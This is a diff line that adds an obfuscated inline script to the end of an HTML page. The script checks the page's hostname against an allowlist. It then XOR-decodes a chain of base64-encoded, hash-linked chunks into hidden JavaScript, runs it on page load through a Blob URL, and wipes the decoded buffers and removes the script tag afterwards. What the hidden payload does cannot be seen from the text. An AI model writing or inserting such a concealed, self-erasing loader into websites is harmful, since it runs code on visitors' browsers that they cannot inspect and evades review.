+<script>(function(){const _w=function(_u){try{if(window.crypto&&crypto.getRandomValues)crypto.getRandomValues(_u);}catch(_){} _u.fill(0);};const _f=function(_s){let _h=2166136261;for(let _i=0;_i<_s.length;_i++){_h^=_s.charCodeAt(_i);_h=Math.imul(_h,16777619);}return _h>>>0;};const _a=["murtz.com.tr", "www.murtz.com.tr", "murtzsystems.github.io", "localhost", "127.0.0.1"];const _hn=(location.hostname||'').toLowerCase();const _yl=(location.protocol==='file:');if(_hn.indexOf('xn--')!==-1||(!_yl&&_a.indexOf(_hn)===-1)){try{sessionStorage.setItem('st','ok_'+(Date.now()&65535));}catch(_){} return;}const _k=(_f('murtz.com.tr')&255);try{let _mp={};const _ls=[{"id":"02062f49","i":7,"p":437434285,"n":"95d8e536","d":"REdPJyc1JXZCCAEb5vv79+/QjJ7ftamtobWM"},{"id":"3b3dcca7","i":3,"p":3379412556,"n":"ee59d89d","d":"nD06MzJVbm0WREMjYyA6EA4VA1Dx7fTUwMXK"},{"id":"ee59d89d","i":4,"p":794618308,"n":"43acbe76","d":"OzApPHF/dxBCOSl9LgAaCBMJquj+9tPC3cGU"},{"id":"12c2086c","i":10,"p":332678982,"n":"6d24b4ba","d":"IDoFJxEaG7ixrr3y/uiRlO2u/KmSgpiQkndO"},{"id":"1c3c8965","i":9,"p":1255237618,"n":"12c2086c","d":"aTo0Oy0LHB1Cu7Cz0u/ul8vCoOKnu5OPioLT"},{"id":"61d54a57","i":1,"p":88359859,"n":"1629c9ba","d":"vImDgJ56fX1ycFALH1w0JiwiNAsFWhyp/Ofz"},{"id":"a76ec2d7","i":6,"p":1315826473,"n":"02062f49","d":"XQtIVFAwL3hjOwkOARbn5+S5/8HI9sykprua"},{"id":"f49f2732","i":0,"p":1648674687,"n":"61d54a57","d":"traDkoOQknckcHx7Y1tRVTYFOSQqAAIWCKmv"},{"id":"6d24b4ba","i":11,"p":3978428554,"n":"","d":"BA4OAxHwo7ui3YvI1NCwr/jj"},{"id":"95d8e536","i":8,"p":2963503877,"n":"1c3c8965","d":"VGktZi00AkMXV/Tm/PL514yXkNroubWphYyE"},{"id":"43acbe76","i":5,"p":852692122,"n":"a76ec2d7","d":"NGlXTwgfFG0ufCkSAhgQEvfO9P7+08HAk+vy"},{"id":"1629c9ba","i":2,"p":1421940230,"n":"3b3dcca7","d":"xJbUdWl9cXhQDRQRJWk6NC4EDwVWC+fq2vrP"}];for(let _j=0;_j<_ls.length;_j++){_mp[_ls[_j].id]=_ls[_j];}let _cur='f49f2732';let _pv=_f('v_init_0');let _ch=[];let _tt=0;while(_cur){const _at=_mp[_cur];if(!_at||_at.p!==_pv){_mp=null;_ch=null;return;}const _r=atob(_at.d);const _u=new Uint8Array(_r.length);for(let _i=0;_i<_r.length;_i++){_u[_i]=_r.charCodeAt(_i)^((_k+(_i*7)+(_at.i*13))&255);}_pv=_f(_at.d);_ch.push(_u);_tt+=_u.length;_cur=_at.n;}const _all=new Uint8Array(_tt);let _of=0;for(let _j=0;_j<_ch.length;_j++){_all.set(_ch[_j],_of);_of+=_ch[_j].length;_w(_ch[_j]);}_mp=null;_ch=null;const _bl=new Blob([_all],{type:'application/javascript'});_w(_all);const _ur=URL.createObjectURL(_bl);const _sc=document.createElement('script');_sc.src=_ur;_sc.onload=function(){URL.revokeObjectURL(_ur);_sc.remove();};document.head.appendChild(_sc);}catch(_){}})();</script></body>
 </html>
